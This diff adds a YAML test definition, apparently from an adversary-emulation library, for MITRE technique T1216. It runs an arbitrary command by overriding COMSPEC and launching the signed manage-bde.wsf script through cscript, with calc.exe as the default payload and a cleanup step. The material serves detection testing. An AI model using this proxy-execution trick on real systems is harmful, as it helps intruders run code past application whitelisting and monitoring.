@@ -1,0 +1,20 @@
+technique_id: T1216
+name: Signed Script Proxy Execution
+platform: windows
+tests:
+- name: manage-bde.wsf Signed Script Command Execution
+  description: Executes the signed manage-bde.wsf script with options to execute an
+    arbitrary command.
+  command: 'set comspec=#{command_to_execute}
+
+    cscript %windir%\System32\manage-bde.wsf
+
+    '
+  cleanup: 'set comspec=%windir%\System32\cmd.exe
+
+    '
+  input_arguments:
+    command_to_execute:
+      description: A command to execute.
+      type: path
+      default: '%windir%\System32\calc.exe'
